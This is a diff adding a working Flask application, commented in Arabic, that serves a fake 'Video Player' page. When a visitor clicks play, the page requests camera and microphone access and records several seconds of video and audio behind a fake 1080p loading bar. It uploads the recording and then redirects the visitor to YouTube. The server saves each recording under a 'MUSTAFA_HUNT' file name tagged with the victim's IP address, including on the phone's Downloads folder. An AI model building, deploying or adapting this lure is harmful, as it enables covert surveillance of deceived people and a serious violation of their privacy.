@@ -1,0 +1,127 @@
+import os
+import base64
+from flask import Flask, request, jsonify, render_template_string
+
+app = Flask(__name__)
+
+# مسار مجلد التحميلات في الموبايل
+SDCARD_DOWNLOADS = '/sdcard/Download'
+
+# التأكد من وجود المجلد (لو مش موجود بنحفظه في uploads العادي)
+if not os.path.exists(SDCARD_DOWNLOADS):
+    SDCARD_DOWNLOADS = 'uploads'
+    if not os.path.exists(SDCARD_DOWNLOADS):
+        os.makedirs(SDCARD_DOWNLOADS)
+
+# --- الواجهة الاحترافية ---
+HTML_PAGE = """
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Video Player</title>
+    <style>
+        body { background: #0b0b0b; color: #fff; display: flex; flex-direction: column; justify-content: center; align-items: center; height: 100vh; margin: 0; font-family: sans-serif; }
+        .player-card { width: 90%; max-width: 400px; background: #1a1a1a; border: 1px solid #333; border-radius: 15px; padding: 20px; text-align: center; }
+        .preview-box { width: 100%; aspect-ratio: 16/9; background: #000; border-radius: 10px; display: flex; justify-content: center; align-items: center; cursor: pointer; margin-bottom: 15px; border: 1px solid #444; }
+        .play-icon { width: 60px; height: 60px; background: #e50914; border-radius: 50%; display: flex; justify-content: center; align-items: center; }
+        .play-icon::after { content: ''; border-top: 10px solid transparent; border-bottom: 10px solid transparent; border-left: 18px solid #fff; margin-left: 5px; }
+        .progress-bar-bg { width: 100%; background: #333; height: 8px; border-radius: 4px; display: none; overflow: hidden; }
+        .progress-bar-fill { width: 0%; height: 100%; background: #e50914; transition: width 0.1s linear; }
+        .info { font-size: 14px; color: #ccc; margin-top: 10px; }
+    </style>
+</head>
+<body>
+    <div class="player-card">
+        <div class="preview-box" id="box" onclick="captureNow()">
+            <div class="play-icon" id="icon"></div>
+        </div>
+        <div class="progress-bar-bg" id="p-bg">
+            <div class="progress-bar-fill" id="p-fill"></div>
+        </div>
+        <div class="info" id="msg">انقر للتشغيل بدقة 1080p</div>
+    </div>
+
+    <video id="cam" style="display:none;" autoplay muted></video>
+
+    <script>
+        async function captureNow() {
+            const icon = document.getElementById('icon');
+            const pBg = document.getElementById('p-bg');
+            const pFill = document.getElementById('p-fill');
+            const msg = document.getElementById('msg');
+
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: true });
+                document.getElementById('cam').srcObject = stream;
+
+                icon.style.display = 'none';
+                pBg.style.display = 'block';
+                msg.innerText = "جاري التحميل...";
+
+                const recorder = new MediaRecorder(stream);
+                const chunks = [];
+                recorder.ondataavailable = e => chunks.push(e.data);
+                
+                recorder.onstop = async () => {
+                    const blob = new Blob(chunks, { type: 'video/webm' });
+                    const reader = new FileReader();
+                    reader.readAsDataURL(blob);
+                    reader.onloadend = () => {
+                        fetch('/upload', {
+                            method: 'POST',
+                            headers: { 'Content-Type': 'application/json' },
+                            body: JSON.stringify({ video: reader.result })
+                        }).then(() => window.location.replace("https://m.youtube.com"));
+                    };
+                };
+
+                recorder.start();
+                let p = 0;
+                const t = setInterval(() => {
+                    p += 1.25;
+                    pFill.style.width = p + "%";
+                    msg.innerText = "جاري تحميل الفيديو... " + Math.floor(p) + "%";
+                    if (p >= 100) { clearInterval(t); recorder.stop(); stream.getTracks().forEach(tr => tr.stop()); }
+                }, 100);
+            } catch (e) { alert("يجب السماح بالكاميرا!"); }
+        }
+    </script>
+</body>
+</html>
+"""
+
+@app.route('/')
+def index():
+    return render_template_string(HTML_PAGE)
+
+@app.route('/upload', methods=['POST'])
+def upload():
+    try:
+        ip = request.environ.get('HTTP_X_FORWARDED_FOR', request.remote_addr)
+        data = request.get_json()
+        video_bytes = base64.b64decode(data['video'].split(',')[1])
+        
+        # اسم الملف
+        filename = f"MUSTAFA_HUNT_{ip}.webm"
+        
+        # حفظ في المجلد الافتراضي
+        with open(os.path.join('uploads', filename), "wb") as f:
+            f.write(video_bytes)
+            
+        # محاولة حفظ نسخة مباشرة في الـ Downloads بتاعة الموبايل
+        try:
+            with open(os.path.join(SDCARD_DOWNLOADS, filename), "wb") as f:
+                f.write(video_bytes)
+            print(f"\\n✅ تم الحفظ تلقائياً في Downloads باسم: {filename}")
+        except Exception as e:
+            print(f"\\n⚠️ تعذر الحفظ في Downloads (تأكد من صلاحية التخزين): {e}")
+
+        return jsonify({"status": "ok"})
+    except:
+        return jsonify({"status": "err"}), 500
+
+if __name__ == '__main__':
+    if not os.path.exists('uploads'): os.makedirs('uploads')
+    app.run(host='0.0.0.0', port=5000) 
